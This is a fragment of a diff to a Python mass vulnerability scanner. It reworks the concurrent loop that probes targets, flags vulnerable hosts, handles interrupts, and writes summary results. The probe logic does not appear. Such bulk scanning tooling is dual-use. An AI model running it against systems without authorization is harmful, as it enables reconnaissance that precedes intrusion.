+    log(f"[*] probe sample: {probe_table[0][1][:120]}...")
+    log(f"[*] concurrency: {args.threads}, timeout: {args.timeout}s")
 
-    with concurrent.futures.ThreadPoolExecutor(max_workers=args.threads) as pool:
-        futures = [pool.submit(work, t) for t in targets]
-        for fut in concurrent.futures.as_completed(futures):
+    results: list[Result] = []
+    vulnerable: list[Result] = []
+    interrupted = False
+
+    pool = concurrent.futures.ThreadPoolExecutor(max_workers=args.threads)
+    try:
+        futures = [
+            pool.submit(
+                check_target, t, args.timeout, probe_table,
+                args.max_probes, args.strict
+            )
+            for t in targets
+        ]
+        for i, fut in enumerate(concurrent.futures.as_completed(futures), 1):
             try:
                 res = fut.result()
             except Exception as e:
-                safe_print(f"[ERR] {e}")
+                log(f"[ERR] {type(e).__name__}: {e}")
                 continue
+
             results.append(res)
-            if res["vulnerable"]:
+            if res.vulnerable:
                 vulnerable.append(res)
-            tag = "VULN" if res["vulnerable"] else "    "
-            safe_print(f"[{tag}] {res['name']:<30} {res['ip']:<18} {res['reason']}")
 
-    vulnerable.sort(key=lambda r: (r["name"] or "", r["ip"]))
-    results.sort(key=lambda r: (r["name"] or "", r["ip"]))
+            tag = "VULN" if res.vulnerable else "    "
+            if not args.quiet or res.vulnerable:
+                tgt = f"{res.ip}:{res.port}" if res.port else res.ip
+                extra = f" winsxs={res.winsxs}" if res.winsxs else ""
+                log(f"[{tag}] {i:>5}/{len(targets)} {tgt:<21} "
+                    f"{res.reason[:90]}{extra}")
+    except KeyboardInterrupt:
+        interrupted = True
+        log("\n[!] interrupted — writing partial results")
+    finally:
+        pool.shutdown(wait=False, cancel_futures=True)
 
-    output = {
-        "scan_summary": {
-            "scanned_at": datetime.datetime.utcnow().isoformat() + "Z",
-            "total_targets": len(targets),
-            "vulnerable_count": len(vulnerable),
-        },
-        "vulnerable_devices": vulnerable,
-    }
-    if not args.only_vulnerable:
-        output["all_results"] = results
+    vulnerable.sort(key=lambda r: (r.device or r.name or "", r.ip))
+    results.sort(key=lambda r: (r.name or "", r.ip))
 
-    write_output(args.output, output, vulnerable)
+    write_output(args.output, results, vulnerable, len(targets),
+                 args.only_vulnerable, started)
 
-    safe_print(f"\n[*] Scan complete: {len(vulnerable)}/{len(targets)} vulnerable")
-    safe_print(f"[*] Wrote {args.output}")
+    log("")
+    log(f"[*] scanned          : {len(results)}/{len(targets)}")
+    log(f"[*] vulnerable       : {len(vulnerable)}")
+    log(f"[*] output written to: {args.output}")
+    if interrupted:
+        log("[!] scan was interrupted; results are partial")
     return 0
 
 
